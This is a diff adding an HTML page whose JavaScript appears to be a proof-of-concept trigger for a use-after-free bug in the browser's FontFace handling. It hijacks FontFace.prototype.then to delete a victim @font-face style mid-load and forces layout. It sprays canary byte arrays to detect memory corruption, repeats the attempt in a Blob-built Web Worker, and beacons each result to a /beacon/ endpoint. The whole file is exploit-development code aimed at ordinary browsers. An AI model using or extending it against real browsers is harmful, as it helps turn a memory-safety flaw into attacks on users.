@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>v995c-diag</title></head>
+<body>
+<script>
+function qs(name, def){ var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)')); return m ? decodeURIComponent(m[1]) : def; }
+var RUN = qs('cb', '995c');
+var LOG = [];
+function bk(tag, msg){
+  var line = tag + "|" + msg;
+  LOG.push(line);
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + encodeURIComponent(tag) + '?d=' + encodeURIComponent(String(msg)) + '&t=' + Date.now() + '&s=1&run=' + encodeURIComponent(RUN);
+  } catch(e) {}
+}
+function flush(){ 
+  var pre = document.getElementById('out');
+  if (pre) pre.textContent = LOG.join("\n");
+  document.title = "done:" + LOG.length;
+  bk("DONE", "lines=" + LOG.length);
+}
+
+// ---------- Canary (fixed checksum) ----------
+var CANARY_N = 100, CANARY_SZ = 400;
+var canaries = [];
+function makeCanaries(){
+  canaries = [];
+  for (var i=0;i<CANARY_N;i++){
+    var a = new Uint8Array(CANARY_SZ);
+    for (var j=0;j<CANARY_SZ;j++) a[j] = 0xde;
+    a[0]=0xde; a[1]=0xad; a[2]=0xbe; a[3]=0xef;
+    canaries.push(a);
+  }
+}
+function canaryChecksum(){
+  var s = 0;
+  for (var i=0;i<canaries.length;i++){
+    var a = canaries[i];
+    // s = (s * 31 + a[j]) >>> 0, scan every byte
+    for (var j=0;j<CANARY_SZ;j++) s = (((s * 31) >>> 0) + a[j]) >>> 0;
+  }
+  return s >>> 0;
+}
+
+// ---------- Main-thread trigger (same TTF for both faces) ----------
+var mainResults = { iters: 0, getterTotal: 0, getterErrors: 0, canaryBefore: 0, canaryAfter: 0, perIter: [] };
+
+function runMainOne(i, cb){
+  var iter = { i: i, getter: 0, getterErr: null, fontsBefore: 0, fontsAfter: 0, faceAStatus: "", faceBStatus: "", t0: 0, t1: 0 };
+  var st = document.createElement('style');
+  st.id = 'victim-style-' + i;
+  st.textContent = '@font-face{font-family:victim' + i + ';src:url(/assets/fonts/p445-font.ttf) format("truetype");}';
+  document.head.appendChild(st);
+
+  var originalThen = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
+  try {
+    Object.defineProperty(FontFace.prototype, 'then', {
+      configurable: true,
+      get: function(){
+        iter.getter++;
+        iter.t0 = performance.now();
+        try {
+          var v = document.getElementById('victim-style-' + i);
+          if (v) v.remove();
+          document.body.offsetHeight;
+        } catch(e) { iter.getterErr = String(e); }
+        iter.t1 = performance.now();
+        return undefined;
+      }
+    });
+  } catch(e) { iter.getterErr = "defineProperty:" + e; }
+
+  // same real TTF for both faces
+  var faceA = new FontFace('faceA' + i, 'url(/assets/fonts/p445-font.ttf)', {});
+  var faceB = new FontFace('faceB' + i, 'url(/assets/fonts/p445-font.ttf)', {});
+  document.fonts.add(faceA);
+  document.fonts.add(faceB);
+  iter.fontsBefore = document.fonts.size;
+
+  var done = false;
+  function finish(){
+    if (done) return; done = true;
+    iter.fontsAfter = document.fonts.size;
+    iter.faceAStatus = faceA.status;
+    try { iter.faceBStatus = faceB.status; } catch(e) { iter.faceBStatus = 'ERR'; }
+    try { if (originalThen) Object.defineProperty(FontFace.prototype, 'then', originalThen); else delete FontFace.prototype.then; } catch(e) {}
+    try { var v = document.getElementById('victim-style-' + i); if (v) v.remove(); } catch(e) {}
+    try { document.fonts.delete(faceA); } catch(e) {}
+    try { document.fonts.delete(faceB); } catch(e) {}
+    mainResults.getterTotal += iter.getter;
+    if (iter.getterErr) mainResults.getterErrors++;
+    mainResults.perIter.push(iter);
+    bk("MAIN_ITER", JSON.stringify(iter));
+    cb();
+  }
+
+  faceA.load().then(function(){ bk("MAIN_LOADED_A", "iter=" + i); finish(); },
+                    function(e){ bk("MAIN_REJECT_A", "iter=" + i + " err=" + e); finish(); });
+  setTimeout(finish, 3000);
+}
+
+function runMainAll(cb){
+  makeCanaries();
+  mainResults.canaryBefore = canaryChecksum();
+  bk("MAIN_CANARY", "before=" + mainResults.canaryBefore + " n=" + canaries.length);
+  var i = 0;
+  function next(){
+    if (i >= 10) {
+      mainResults.canaryAfter = canaryChecksum();
+      bk("MAIN_CANARY", "after=" + mainResults.canaryAfter);
+      bk("MAIN_SUMMARY", "iters=" + mainResults.iters + " getterTotal=" + mainResults.getterTotal + " getterErrors=" + mainResults.getterErrors + " canaryChanged=" + (mainResults.canaryBefore !== mainResults.canaryAfter ? 1 : 0));
+      var verdict = (mainResults.canaryBefore !== mainResults.canaryAfter) ? "CANARY_CHANGED" : (mainResults.getterTotal > 0 ? "TRIGGER_STABLE_NO_PHYSICAL_UAF" : "NO_TRIGGER");
+      bk("MAIN_VERDICT", verdict);
+      cb(verdict);
+      return;
+    }
+    requestAnimationFrame(function(){
+      runMainOne(i, function(){ mainResults.iters++; i++; setTimeout(next, 50); });
+    });
+  }
+  next();
+}
+
+// ---------- Worker path (optional) ----------
+function runWorkerPath(cb){
+  var result = { supported: false, error: null, raw: null };
+  try {
+    if (typeof Worker === 'undefined') { result.error = 'no-Worker'; bk('WORKER_PATH', JSON.stringify(result)); return cb(result); }
+    if (typeof Blob === 'undefined') { result.error = 'no-Blob'; bk('WORKER_PATH', JSON.stringify(result)); return cb(result); }
+    var src = [
+      'self.onmessage = async function(e){',
+      '  var out = { hasFonts: !!self.fonts, hasFontFace: (typeof FontFace !== "undefined"), hasDocument: (typeof document !== "undefined"), iters:0, getterTotal:0, errors:[], notes:[] };',
+      '  try {',
+      '    if (!self.fonts || typeof FontFace === "undefined") { out.notes.push("no-fonts-or-FontFace"); self.postMessage(out); return; }',
+      '    for (var i=0;i<3;i++){',
+      '      var iter={i:i,getter:0,faceA:"",faceB:"",err:null};',
+      '      var orig = Object.getOwnPropertyDescriptor(FontFace.prototype,"then");',
+      '      try {',
+      '        Object.defineProperty(FontFace.prototype,"then",{configurable:true,get:function(){iter.getter++; return undefined;}});',
+      '        var a=new FontFace("wa"+i,"url(/assets/fonts/p445-font.ttf)");',
+      '        var b=new FontFace("wb"+i,"url(/assets/fonts/p445-font.ttf)");',
+      '        try{ self.fonts.add(a); self.fonts.add(b);}catch(e){iter.err="add:"+e;}',
+      '        try{ await a.load(); iter.faceA=a.status;}catch(e){iter.faceA="reject:"+e;}',
+      '        try{ iter.faceB=b.status;}catch(e){iter.faceB="err:"+e;}',
+      '        try{ self.fonts.delete(a); self.fonts.delete(b);}catch(e){}',
+      '      } catch(e){ iter.err=String(e); }',
+      '      try{ if(orig) Object.defineProperty(FontFace.prototype,"then",orig); else delete FontFace.prototype.then; }catch(e){}',
+      '      out.getterTotal += iter.getter; out.iters++; out.last = iter;',
+      '    }',
+      '  } catch(e){ out.errors.push(String(e)); }',
+      '  self.postMessage(out);',
+      '};'
+    ].join('\n');
+    var blob = new Blob([src], {type:'text/javascript'});
+    var url = URL.createObjectURL(blob);
+    var w = new Worker(url);
+    var done = false;
+    var to = setTimeout(function(){ if(done) return; done=true; try{w.terminate();}catch(e){} result.error='timeout'; bk('WORKER_PATH', JSON.stringify(result)); cb(result); }, 8000);
+    w.onmessage = function(ev){ if(done) return; done=true; clearTimeout(to); try{w.terminate();}catch(e){} try{URL.revokeObjectURL(url);}catch(e){} result.supported=true; result.raw=ev.data; bk('WORKER_PATH', JSON.stringify(result)); cb(result); };
+    w.onerror = function(ev){ if(done) return; done=true; clearTimeout(to); try{w.terminate();}catch(e){} try{URL.revokeObjectURL(url);}catch(e){} result.error='worker-error:'+(ev && ev.message?ev.message:'?'); bk('WORKER_PATH', JSON.stringify(result)); cb(result); };
+    w.postMessage('go');
+  } catch(e){
+    result.error = 'throw:' + e;
+    bk('WORKER_PATH', JSON.stringify(result));
+    cb(result);
+  }
+}
+
+// ---------- Bootstrap ----------
+bk("BOOT", "v995c run=" + RUN + " main=sameTTF canaryChecksum=mul31-byte workerPath=attempt");
+// basic worker capability check (reuse quick check)
+(function(){
+  var cap = { defined: typeof Worker !== 'undefined', blob: null };
+  if (!cap.defined) { bk('WORKER_CAP', JSON.stringify(cap)); runMainAll(function(){ runWorkerPath(function(){ bk('VERDICT_COMPARE','main_done'); flush(); }); }); return; }
+  try {
+    var b = new Blob(["self.onmessage=function(e){self.postMessage('pong')};"], {type:'text/javascript'});
+    var u = URL.createObjectURL(b); var w = new Worker(u);
+    var t = setTimeout(function(){ cap.blob='timeout'; try{w.terminate();}catch(e){} bk('WORKER_CAP', JSON.stringify(cap)); runMainAll(function(){ runWorkerPath(function(){ bk('VERDICT_COMPARE','main_done'); flush(); }); }); }, 1500);
+    w.onmessage=function(){ clearTimeout(t); cap.blob='ok'; try{w.terminate();}catch(e){} try{URL.revokeObjectURL(u);}catch(e){} bk('WORKER_CAP', JSON.stringify(cap)); runMainAll(function(){ runWorkerPath(function(){ bk('VERDICT_COMPARE','main_done'); flush(); }); }); };
+    w.onerror=function(e){ clearTimeout(t); cap.blob='error'; try{w.terminate();}catch(e){} bk('WORKER_CAP', JSON.stringify(cap)); runMainAll(function(){ runWorkerPath(function(){ bk('VERDICT_COMPARE','main_done'); flush(); }); }); };
+    w.postMessage('ping');
+  } catch(e) { cap.blob='throw'; bk('WORKER_CAP', JSON.stringify(cap)); runMainAll(function(){ runWorkerPath(function(){ bk('VERDICT_COMPARE','main_done'); flush(); }); }); }
+})();
+</script>
+<pre id="out" style="white-space:pre-wrap;font-size:12px"></pre>
+</body></html>
